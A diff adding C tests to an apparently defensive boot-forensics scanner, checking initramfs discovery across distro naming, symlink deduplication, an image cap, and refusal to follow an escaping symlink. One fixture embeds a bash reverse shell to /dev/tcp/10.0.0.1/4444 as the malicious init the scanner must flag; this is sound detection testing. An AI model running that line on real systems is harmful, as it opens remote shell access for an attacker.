@@ -392,6 +392,106 @@ static void test_quarantine_export(void) {
     TEST_PASS("test_quarantine_export");
 }
 
+/* Write <root>/boot/<name> as a one-file newc archive holding init = body. */
+static void write_initrd(const char *name, const char *body) {
+    uint8_t buf[1024] = {0};
+    size_t off = 0;
+    const char *names[2] = {"init", "TRAILER!!!"};
+    const char *data[2] = {body, ""};
+    for (int i = 0; i < 2; i++) {
+        char hdr[111];
+        size_t ns = strlen(names[i]) + 1, dl = strlen(data[i]);
+        snprintf(hdr, sizeof(hdr), "070701%08X%08X%08X%08X%08X%08X%08X%08X%08X%08X%08X%08X%08X", 1U, 0100755U, 0U, 0U,
+                 1U, 0U, (unsigned)dl, 0U, 0U, 0U, 0U, (unsigned)ns, 0U);
+        memcpy(buf + off, hdr, 110);
+        memcpy(buf + off + 110, names[i], ns);
+        off = (off + 110 + ns + 3U) & ~(size_t)3U;
+        memcpy(buf + off, data[i], dl);
+        off = (off + dl + 3U) & ~(size_t)3U;
+    }
+    char p[512];
+    snprintf(p, sizeof(p), "%s/boot/%s", g_root, name);
+    FILE *fp = fopen(p, "wb");
+    if (fp) {
+        fwrite(buf, 1, off, fp);
+        fclose(fp);
+    }
+}
+
+static void rm_boot(const char *name) {
+    char p[512];
+    snprintf(p, sizeof(p), "%s/boot/%s", g_root, name);
+    unlink(p);
+}
+
+/* Every distro's naming is found, a symlink to an image is audited once, a finding names its image. */
+static void test_initramfs_discovery(void) {
+    TEST_START("test_initramfs_discovery");
+    static const char BENIGN[] = "#!/bin/sh\nexec switch_root /root /sbin/init\n";
+    static const char EVIL[] = "#!/bin/sh\nbash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n";
+    write_initrd("initrd.img-6.1.0-18-amd64", BENIGN);            /* Debian/Ubuntu */
+    write_initrd("initramfs-6.8.5-301.fc40.x86_64.img", BENIGN);  /* Fedora/RHEL/Arch */
+    write_initrd("initrd-6.4.0-150600.23-default", BENIGN);       /* openSUSE */
+    write_initrd("initramfs-lts", EVIL);                          /* Alpine */
+    write_initrd("vmlinuz-6.1.0-18-amd64", EVIL);                 /* not an initramfs name */
+    char link[512];
+    snprintf(link, sizeof(link), "%s/boot/initrd.img", g_root);
+    ASSERT_INT_EQ(symlink("initrd.img-6.1.0-18-amd64", link), 0, "initrd.img symlink");
+    snprintf(link, sizeof(link), "%s/initrd.img", g_root);
+    ASSERT_INT_EQ(symlink("boot/initrd.img-6.1.0-18-amd64", link), 0, "root-level initrd.img symlink");
+
+    forensic_scan_report_t *r = calloc(1, sizeof(*r));
+    ASSERT_INT_EQ(forensic_scan_run(NULL, g_root, NULL, NULL, NULL, NULL, r), BOOTO_OK, "Scan must run");
+    ASSERT_INT_EQ(r->status[SCAN_MOD_INITRAMFS], SCAN_STATUS_OK, "Initramfs engine ran");
+    ASSERT_INT_EQ(r->initramfs.images_audited, 4, "Four distinct images; symlinks deduplicated");
+    ASSERT_INT_EQ(r->initramfs.images_skipped, 0, "None past the cap");
+    ASSERT_STR_EQ(r->note[SCAN_MOD_INITRAMFS], "4 image(s) audited", "Note counts images");
+    ASSERT_TRUE(r->initramfs.threats_detected > 0, "The Alpine image's reverse shell is found");
+    for (int i = 0; i < r->initramfs.threats_detected && i < MAX_INITRAMFS_THREATS; i++)
+        ASSERT_TRUE(strncmp(r->initramfs.findings[i].file_path, "initramfs-lts:", 14) == 0, "Only the Alpine image is flagged");
+    ASSERT_TRUE(r->initramfs.findings[0].severity >= SEVERITY_HIGH, "Reverse shell stays HIGH or above");
+
+    /* Past the cap of 8: the rest are counted, and the scan cannot be CLEAN. */
+    rm_boot("initramfs-lts");
+    char name[64];
+    for (int i = 0; i < 6; i++) {
+        snprintf(name, sizeof(name), "initramfs-5.%d.img", i);
+        write_initrd(name, BENIGN);
+    }
+    ASSERT_INT_EQ(forensic_scan_run(NULL, g_root, NULL, NULL, NULL, NULL, r), BOOTO_OK, "Scan must run");
+    ASSERT_INT_EQ(r->initramfs.images_audited, 8, "Cap of 8 images");
+    ASSERT_INT_EQ(r->initramfs.images_skipped, 1, "Ninth image counted as skipped");
+    ASSERT_STR_EQ(r->note[SCAN_MOD_INITRAMFS], "8 of 9 images audited", "Note shows the gap");
+    ASSERT_TRUE(r->verdict != SCAN_VERDICT_CLEAN, "Unaudited image: never CLEAN");
+    free(r);
+
+    for (int i = 0; i < 6; i++) {
+        snprintf(name, sizeof(name), "initramfs-5.%d.img", i);
+        rm_boot(name);
+    }
+    rm_boot("initrd.img");
+    rm_boot("initrd.img-6.1.0-18-amd64");
+    rm_boot("initramfs-6.8.5-301.fc40.x86_64.img");
+    rm_boot("initrd-6.4.0-150600.23-default");
+    rm_boot("vmlinuz-6.1.0-18-amd64");
+    unlink(link);
+    TEST_PASS("test_initramfs_discovery");
+}
+
+/* An absolute symlink must not hand the live system's initrd to the audit. */
+static void test_initramfs_symlink_escape(void) {
+    TEST_START("test_initramfs_symlink_escape");
+    char link[512];
+    snprintf(link, sizeof(link), "%s/boot/initramfs-escape.img", g_root);
+    ASSERT_INT_EQ(symlink("/etc/passwd", link), 0, "Absolute symlink out of root");
+    forensic_scan_report_t *r = calloc(1, sizeof(*r));
+    ASSERT_INT_EQ(forensic_scan_run(NULL, g_root, NULL, NULL, NULL, NULL, r), BOOTO_OK, "Scan must run");
+    ASSERT_INT_EQ(r->status[SCAN_MOD_INITRAMFS], SCAN_STATUS_NA, "Escape not followed: no initramfs");
+    free(r);
+    unlink(link);
+    TEST_PASS("test_initramfs_symlink_escape");
+}
+
 int main(void) {
     printf("\n--- Running Forensic Scan Orchestrator Tests ---\n");
     if (!mkdtemp(g_root)) {
@@ -414,6 +514,8 @@ int main(void) {
     test_finding_list();
     test_invalid_args();
     test_quarantine_export();
+    test_initramfs_discovery();
+    test_initramfs_symlink_escape();
     char cmd[128];
     snprintf(cmd, sizeof(cmd), "rm -rf '%s'", g_root);
     if (system(cmd) != 0) fprintf(stderr, "warning: cleanup of %s failed\n", g_root);
